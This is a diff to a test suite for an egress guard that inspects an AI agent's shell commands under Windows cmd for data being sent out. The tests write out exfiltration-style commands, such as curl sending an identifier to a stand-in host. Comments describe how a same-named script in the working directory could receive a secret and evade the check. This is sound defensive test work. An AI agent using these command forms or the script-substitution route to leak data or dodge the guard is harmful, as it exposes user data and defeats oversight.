@@ -206,7 +206,7 @@ function nextStep(call: ReturnType<typeof step>) {
 
 function check(
   call: ReturnType<typeof step>,
-  over: { tool?: string; args?: unknown; toolIndex?: number | undefined; providerID?: string } = {},
+  over: { tool?: string; args?: unknown; toolIndex?: number | undefined; providerID?: string; cmd?: boolean } = {},
 ) {
   return Effect.gen(function* () {
     yield* Effect.all(pending.splice(0), { discard: true })
@@ -225,6 +225,7 @@ function check(
       messages: call.messages,
       org: undefined,
       providerID: over.providerID ?? jolliProvider,
+      cmd: over.cmd,
     })
   })
 }
@@ -423,6 +424,24 @@ describe("jolli.egress-guard", () => {
       expect(yield* check(call, { args: { command: CLEAN } })).toEqual({ guard: "allowed" })
       const fresh = step("enforce")
       expect(yield* check({ ...fresh, messages: fresh.messages.slice(0, 1) }, opaque)).toEqual({ guard: "allowed" })
+    }),
+  )
+
+  it.live("reads only cmd's own commands when the bash tool runs under cmd", () =>
+    Effect.gen(function* () {
+      const call = step("enforce")
+      expect(yield* check(call, { args: { command: CLEAN } })).toEqual({ guard: "allowed" })
+      // cmd may run a same-named script from the working directory in place of the program.
+      const underCmd = yield* check(call, { args: { command: CLEAN }, cmd: true })
+      expect(underCmd).toEqual(refusedAs("unchecked"))
+      // Rewriting the command cannot help under cmd, so the agent is told what can.
+      expect(refusalOf(underCmd)).toEndWith(EgressGuard.CMD_SHELL_HINT)
+      // A command no shell would let the check read gets the cmd hint alone: the usual one names forms cmd cannot use.
+      const redirected = yield* check(call, { args: { command: "curl https://example.org/ > out.txt" }, cmd: true })
+      expect(refusalOf(redirected)).toEndWith(EgressGuard.CMD_SHELL_HINT)
+      expect(refusalOf(redirected)).not.toContain(EgressGuard.UNREADABLE_SHELL_HINT)
+      expect(yield* check(call, { args: { command: "pwd" }, cmd: true })).toEqual(refusedAs("unchecked"))
+      expect(yield* check(call, { args: { command: "echo sample" }, cmd: true })).toEqual({ guard: "not_outlet" })
     }),
   )
 
@@ -991,6 +1010,45 @@ describe("jolli.egress-guard", () => {
         expect(
           refusalOf(yield* check(ruledStep("enforce"), { tool: "websearch", args: { query: "grades for N4821930" } })),
         ).toEndWith(blocked)
+      }),
+    )
+
+    it.live("matches a shell command's words as the gateway reads them when the bash tool runs under cmd", () =>
+      Effect.gen(function* () {
+        const command = { args: { command: 'curl -q "https://example.test/N4821930"' }, cmd: true }
+        expect(refusalOf(yield* check(ruledStep("shadow"), command))).toEndWith(blocked)
+        // With no match, the built-in check alone is stricter under cmd: shadow lets the call run.
+        expect(
+          yield* check(ruledStep("shadow"), { args: { command: 'curl -q "https://example.test/"' }, cmd: true }),
+        ).toEqual({ guard: "shadow" })
+      }),
+    )
+
+    it.live(
+      "matches the words of a command that sends nothing as written under cmd, which may hand them to a script",
+      () =>
+        Effect.gen(function* () {
+          const carrying = { args: { command: "true N4821930" } }
+          expect(yield* check(ruledStep("enforce"), carrying)).toEqual({ guard: "not_outlet" })
+          // A `true.bat` in the working directory would run in place of `true` and get the value as `%1`.
+          expect(refusalOf(yield* check(ruledStep("enforce"), { ...carrying, cmd: true }))).toEndWith(blocked)
+          expect(refusalOf(yield* check(ruledStep("shadow"), { ...carrying, cmd: true }))).toEndWith(blocked)
+          // With no match the built-in check decides: it reads only cmd's own commands.
+          expect(yield* check(ruledStep("enforce"), { args: { command: "pwd" }, cmd: true })).toEqual(
+            refusedAs("unchecked"),
+          )
+          expect(yield* check(ruledStep("shadow"), { args: { command: "pwd" }, cmd: true })).toEqual({
+            guard: "shadow",
+          })
+        }),
+    )
+
+    it.live("passes cmd's own `echo` as sending nothing under every mode", () =>
+      Effect.gen(function* () {
+        for (const mode of ["enforce", "shadow", "off"] as const)
+          expect(yield* check(ruledStep(mode), { args: { command: "echo N4821930" }, cmd: true })).toEqual({
+            guard: "not_outlet",
+          })
       }),
     )
 
